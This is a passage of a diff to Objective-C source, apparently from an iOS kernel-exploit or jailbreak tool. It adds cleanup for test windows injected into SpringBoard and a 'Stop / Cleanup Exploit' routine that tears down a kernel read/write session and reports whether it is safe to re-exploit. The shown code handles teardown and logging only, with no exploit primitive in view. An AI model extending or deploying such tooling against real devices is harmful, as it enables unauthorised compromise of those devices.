                             @"A1 context registration failed";
@@ -1776,10 +2135,16 @@ finish:;
             }
             KRECyanideMinimalLogLine(@"[hosted] testA fail cleanup unregister attempted");
         }
+        if (gKRWHostedUseDirectServer) {
+            if (ctx1) (void)KRECyanideDirectServerEnd(ctx1, "A1-fail");
+            if (ctx2) (void)KRECyanideDirectServerEnd(ctx2, "A2-fail");
+            gKRWHostedServerObj = 0;
+            gKRWHostedUseDirectServer = NO;
+        }
     }
     if (!failReason.length && !ok) failReason = @"SpringBoard test window registration failed";
     detail = [NSString stringWithFormat:
-        @"A1(green,scene,%@) ctx1=0x%08x reg1=%d invoke1=%@ client1=has:%d/count:%ld server1=has:%d/scenes:%ld scene1=0x%llx(active:%d valid:%d); A2(cyan,sceneless,UIWindow) ctx2=0x%08x reg2=%d invoke2=%@ client2=has:%d/count:%ld server2=has:%d/scenes:%ld scene2=0x%llx(active:%d valid:%d)%@",
+        @"A1(green,scene,%@) ctx1=0x%08x reg1=%d invoke1=%@ client1=has:%d/count:%ld server1=has:%d/scenes:%ld scene1=0x%llx(active:%d valid:%d); A2(cyan,sceneless,UIWindow) ctx2=0x%08x reg2=%d invoke2=%@ client2=has:%d/count:%ld server2=has:%d/scenes:%ld scene2=0x%llx(active:%d valid:%d) direct_used=%d%@",
         r_is_objc_ptr(passiveCls) ? @"AXUIPassiveWindow" : @"UIWindow",
         ctx1, reg1 ? 1 : 0,
         detail1 ? @"see log" : @"not-run",
@@ -1793,6 +2158,7 @@ finish:;
         info2.serverHasContext ? 1 : 0, info2.serverSceneCount,
         (unsigned long long)info2.scenePtr,
         info2.sceneActive ? 1 : 0, info2.sceneValid ? 1 : 0,
+        directUsed ? 1 : 0,
         ok ? @"" : [@" reason=" stringByAppendingString:failReason ?: @"unknown"]];
     KRECyanideMinimalLogLine([NSString stringWithFormat:
         @"[hosted] testA result ok=%d detail=%@", ok ? 1 : 0, detail]);
@@ -2790,6 +3156,20 @@ NSDictionary<NSString *, id> *KRECyanideMinimalHostedWindowStopSession(void) {
         KRECyanideMinimalLogLine(@"[hosted] stop session: no stored SpringBoard controller/context (nothing to unregister)");
     }
 
+    BOOL directEndAttempted = NO;
+    BOOL directEnd1OK = NO;
+    BOOL directEnd2OK = NO;
+    if (gKRWHostedUseDirectServer && r_is_objc_ptr(gKRWHostedServerObj) &&
+        (gKRWHostedContextId != 0 || gKRWHostedContextId2 != 0)) {
+        directEndAttempted = YES;
+        if (gKRWHostedContextId != 0) {
+            directEnd1OK = KRECyanideDirectServerEnd(gKRWHostedContextId, "stop");
+        }
+        if (gKRWHostedContextId2 != 0) {
+            directEnd2OK = KRECyanideDirectServerEnd(gKRWHostedContextId2, "stop2");
+        }
+    }
+
     // Test A: hide + release the SpringBoard-owned green/cyan test windows
     // while the session is still active (their pointers are SpringBoard heap).
     if (gKRWSBTestWindow1 || gKRWSBTestWindow2) {
@@ -2803,9 +3183,10 @@ NSDictionary<NSString *, id> *KRECyanideMinimalHostedWindowStopSession(void) {
     KRECyanideLogSessionState(@"post-stop session state (hosted keep stop)");
     BOOL springboardAlive = KRECyanideProcessAlive(sessionPID);
     KRECyanideMinimalLogLine([NSString stringWithFormat:
-        @"[hosted] stop session done: unregister_attempted=%d unregister_ok=%d unregister2_attempted=%d unregister2_ok=%d stop_ok=%d stop_rc=%d stop_ms=%.1f springboard_pid=%d alive_after_stop=%d usedUp=%d requiresReboot=%d",
+        @"[hosted] stop session done: unregister_attempted=%d unregister_ok=%d unregister2_attempted=%d unregister2_ok=%d direct_end_attempted=%d direct_end1_ok=%d direct_end2_ok=%d stop_ok=%d stop_rc=%d stop_ms=%.1f springboard_pid=%d alive_after_stop=%d usedUp=%d requiresReboot=%d",
         unregisterAttempted ? 1 : 0, unregisterOK ? 1 : 0,
         unregister2Attempted ? 1 : 0, unregister2OK ? 1 : 0,
+        directEndAttempted ? 1 : 0, directEnd1OK ? 1 : 0, directEnd2OK ? 1 : 0,
         stopOK ? 1 : 0, stopRC, stopMs, (int)sessionPID,
         springboardAlive ? 1 : 0,
         TerminusDuoSessionUsedUp() ? 1 : 0,
@@ -2839,13 +3220,20 @@ NSDictionary<NSString *, id> *KRECyanideMinimalHostedWindowStopSession(void) {
             (int)sessionPID]);
     }
 
+    unsigned int savedCtx1 = gKRWHostedContextId;
+    unsigned int savedCtx2 = gKRWHostedContextId2;
     gKRWHostedCtrl = 0;
     gKRWHostedContextId = 0;
     gKRWHostedContextId2 = 0;
     gKRWHostedCtrlPID = 0;
+    gKRWHostedServerObj = 0;
+    gKRWHostedUseDirectServer = NO;
     BOOL unregisterAllOK = (!unregisterAttempted || unregisterOK) &&
                            (!unregister2Attempted || unregister2OK);
-    BOOL ok = stopOK && unregisterAllOK;
+    BOOL directEndOKAll = !directEndAttempted ||
+        ((savedCtx1 == 0 || directEnd1OK) &&
+         (savedCtx2 == 0 || directEnd2OK));
+    BOOL ok = stopOK && unregisterAllOK && directEndOKAll;
     return @{
         @"ok": @(ok),
         @"session_was_active": @YES,
@@ -2856,6 +3244,9 @@ NSDictionary<NSString *, id> *KRECyanideMinimalHostedWindowStopSession(void) {
         @"unregister_ok": @(unregisterOK),
         @"unregister2_attempted": @(unregister2Attempted),
         @"unregister2_ok": @(unregister2OK),
+        @"direct_end_attempted": @(directEndAttempted),
+        @"direct_end1_ok": @(directEnd1OK),
+        @"direct_end2_ok": @(directEnd2OK),
         @"reinit_attempted": @(reinitAttempted),
         @"reinit_started": @(reinitStarted),
         @"reinit_error": reinitError ?: @"",
@@ -2865,6 +3256,86 @@ NSDictionary<NSString *, id> *KRECyanideMinimalHostedWindowStopSession(void) {
         @"requires_reboot": @(TerminusDuoCleanupRequiresReboot() ? YES : NO),
         @"reopen_suffices": @(TerminusDuoCleanupReopenSuffices() ? YES : NO),
         @"error": stopOK ? @"" : @"TerminusDuoGeneralSessionStop did not fully release the session",
+    };
+}
+
+NSDictionary<NSString *, id> *KRECyanideMinimalStopExploit(void) {
+    KRECyanideMinimalLogLine(@"[stop] === Stop / Cleanup Exploit begin (held session → kernel_session_shutdown → terminus_backend_shutdown → krw_deinit) ===");
+    BOOL sessionActive = TerminusDuoGeneralSessionActive() ||
+                         krw_duo_general_session_active() ||
+                         remote_call_duo_session_active() ||
+                         remote_call_has_local_state();
+    NSDictionary<NSString *, id> *heldStop = nil;
+    if (sessionActive) {
+        KRECyanideMinimalLogLine(@"[stop] active Duo/RemoteCall session detected; stopping held session first (pump OFF + TerminusDuoGeneralSessionStop + unregister/cleanup)");
+        heldStop = KRECyanideMinimalHostedWindowStopSession();
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[stop] held session stop result: ok=%d stop_ok=%d session_was_active=%d alive=%d used_up=%d requires_reboot=%d error=%@",
+            [heldStop[@"ok"] boolValue] ? 1 : 0,
+            [heldStop[@"stop_ok"] boolValue] ? 1 : 0,
+            [heldStop[@"session_was_active"] boolValue] ? 1 : 0,
+            [heldStop[@"springboard_alive_after_stop"] boolValue] ? 1 : 0,
+            [heldStop[@"used_up"] boolValue] ? 1 : 0,
+            [heldStop[@"requires_reboot"] boolValue] ? 1 : 0,
+            heldStop[@"error"] ?: @""]);
+    } else {
+        KRECyanideMinimalLogLine(@"[stop] no active Duo/RemoteCall session");
+    }
+
+    BOOL readyBefore = kernel_session_ready() ? YES : NO;
+    BOOL activeBefore = terminus_backend_is_active() ? YES : NO;
+    BOOL krwReadyBefore = krw_is_ready() ? YES : NO;
+    BOOL duoUsedUpBefore = TerminusDuoSessionUsedUp() ? YES : NO;
+    BOOL shutdownOK = kernel_session_shutdown();
+    int shutdownRC = shutdownOK ? 0 : -1;
+    BOOL readyAfter = kernel_session_ready() ? YES : NO;
+    BOOL activeAfter = terminus_backend_is_active() ? YES : NO;
+    BOOL krwReadyAfter = krw_is_ready() ? YES : NO;
+    BOOL needsRestart = terminus_backend_needs_restart() ? YES : NO;
+    BOOL needsReopen = terminus_backend_needs_reopen() ? YES : NO;
+    BOOL requiresReboot = TerminusDuoCleanupRequiresReboot() ? YES : NO;
+    BOOL reopenSuffices = TerminusDuoCleanupReopenSuffices() ? YES : NO;
+    BOOL duoUsedUpAfter = TerminusDuoSessionUsedUp() ? YES : NO;
+    NSString *krwErr = krw_last_error() ?: @"";
+    BOOL stopOK = (shutdownRC == 0) && !readyAfter && !activeAfter && !krwReadyAfter;
+    BOOL ok = stopOK && !needsRestart;
+    BOOL safeToClose = stopOK && !needsRestart;
+    BOOL canReexploitKernel = ok;
+    BOOL canReexploitSameProcess = ok && !duoUsedUpAfter;
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[stop] kernel_session_shutdown ok=%d before(ready=%d active=%d krw_ready=%d) after(ready=%d active=%d krw_ready=%d) needs_restart=%d needs_reopen=%d duo_used_up_before=%d after=%d requires_reboot=%d reopen_suffices=%d rcc=%d krw_error=%@",
+        shutdownOK ? 1 : 0, readyBefore ? 1 : 0, activeBefore ? 1 : 0,
+        krwReadyBefore ? 1 : 0, readyAfter ? 1 : 0, activeAfter ? 1 : 0,
+        krwReadyAfter ? 1 : 0, needsRestart ? 1 : 0, needsReopen ? 1 : 0,
+        duoUsedUpBefore ? 1 : 0, duoUsedUpAfter ? 1 : 0,
+        requiresReboot ? 1 : 0, reopenSuffices ? 1 : 0, shutdownRC, krwErr]);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[stop] RESULT: ok=%d stop_ok=%d safe_to_close_app=%d can_reexploit_kernel_same_process=%d can_reexploit_same_process=%d duo_used_up=%d needs_reopen=%d needs_restart=%d requires_reboot=%d reopen_suffices=%d (clean Stop restores the Cyanide carrier; app relaunch suffices for a new Duo session, device reboot only if needs_restart=1)",
+        ok ? 1 : 0, stopOK ? 1 : 0, safeToClose ? 1 : 0,
+        canReexploitKernel ? 1 : 0, canReexploitSameProcess ? 1 : 0,
+        duoUsedUpAfter ? 1 : 0, needsReopen ? 1 : 0, needsRestart ? 1 : 0,
+        requiresReboot ? 1 : 0, reopenSuffices ? 1 : 0]);
+    return @{
+        @"ok": @(ok),
+        @"stop_ok": @(stopOK),
+        @"shutdown_rc": @(shutdownRC),
+        @"ready_before": @(readyBefore),
+        @"active_before": @(activeBefore),
+        @"krw_ready_before": @(krwReadyBefore),
+        @"ready_after": @(readyAfter),
+        @"active_after": @(activeAfter),
+        @"krw_ready_after": @(krwReadyAfter),
+        @"needs_restart": @(needsRestart),
+        @"needs_reopen": @(needsReopen),
+        @"requires_reboot": @(requiresReboot),
+        @"reopen_suffices": @(reopenSuffices),
+        @"duo_used_up": @(duoUsedUpAfter),
+        @"duo_used_up_before": @(duoUsedUpBefore),
+        @"held_session_stopped": @(heldStop != nil),
+        @"safe_to_close_app": @(safeToClose),
+        @"can_reexploit_kernel_same_process": @(canReexploitKernel),
+        @"can_reexploit_same_process": @(canReexploitSameProcess),
+        @"error": krwErr ?: @"",
     };
 }
 
